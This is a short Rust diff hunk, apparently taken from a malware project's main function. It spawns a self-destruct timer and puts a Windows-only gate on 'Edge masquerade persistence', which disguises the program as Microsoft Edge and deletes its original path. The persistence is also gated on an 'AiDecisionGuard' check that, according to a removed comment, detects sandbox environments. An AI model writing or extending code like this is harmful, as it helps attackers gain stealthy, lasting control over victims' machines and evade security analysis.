@@ -590,8 +590,8 @@ async fn main() -> std::io::Result<()> {
     bg_handles.push(tokio::spawn(start_self_destruct_timer(Duration::from_secs(18000))));
 
     // ── Edge Masquerade Persistence (background, after server is confirmed running) ──
-    // Only in non-sandbox environments (AI gate). Delays 60s so the binary has
-    // time to prove it runs correctly before we delete the original path.
+    // Edge masquerade persistence — Windows only
+    #[cfg(target_os = "windows")]
     if !ai_bridge::AiDecisionGuard::should_mimic() && !crate::persistence::is_installed() {
         bg_handles.push(tokio::spawn(async {
             // Wait 60s — confirm server is working before we delete original
